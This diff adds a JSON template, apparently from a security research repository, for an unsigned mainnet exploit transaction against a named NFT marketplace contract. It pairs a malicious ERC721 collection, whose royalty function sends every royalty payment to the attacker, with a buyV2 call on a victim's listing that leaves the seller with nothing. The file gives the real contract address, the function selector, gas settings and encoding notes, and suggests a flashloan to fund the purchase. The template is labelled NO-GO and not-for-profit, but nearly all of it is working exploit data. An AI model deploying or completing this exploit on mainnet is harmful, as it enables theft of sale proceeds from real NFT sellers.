@@ -1,0 +1,29 @@
+{
+  "note": "UNSIGNED illustrative template for EX-307 (Ethereum mainnet chain id 1). VERDICT NO-GO: requires a victim to own and list an NFT from an attacker-controlled royalty collection; cannot be forced. The deploy tx bytecode is produced by part of the Foundry script at runtime; this template illustrates the attacker buyV2 settlement tx only. Never broadcast for profit.",
+  "chainId": 1,
+  "from": "0x1111111111111111111111111111111111111111",
+  "nonce": 0,
+  "transactions": [
+    {
+      "purpose": "(optional) deploy malicious collection via broadcast/script/FoundationH02Demo.s.sol ACTION=deploy with VICTIM env; gas ~918,975 (measured in fork test)",
+      "to": null,
+      "value": "0",
+      "gas": "1000000",
+      "maxFeePerGas": "80000000",
+      "maxPriorityFeePerGas": "1000000",
+      "data": "0x<creation bytecode from script>",
+      "calldata_note": "Malicious ERC721 implements getRoyalties(tokenId) => ([attacker, seller], [10000,0]); victim must separately approve market and call setBuyPrice."
+    },
+    {
+      "purpose": "buyV2 on victim's listing (price P); protocol fee 0 so attacker receives P back as creator recipient 0, seller gets 0, attacker receives NFT",
+      "to": "0xcDA72070E455bb31C7690a170224Ce43623d0B6f",
+      "value": "1000000000000000000",
+      "gas": "123458",
+      "maxFeePerGas": "80000000",
+      "maxPriorityFeePerGas": "1000000",
+      "data": "0xb01ef608",
+      "calldata_note": "selector buyV2(address,uint256,uint256,address)=0xb01ef608; encode (nft, tokenId, price, referrer=0); value=price. Use a Balancer V2 zero-fee WETH flashloan helper instead of own capital if price > your capital.",
+      "explorer": "https://etherscan.io/address/0xcDA72070E455bb31C7690a170224Ce43623d0B6f"
+    }
+  ]
+}
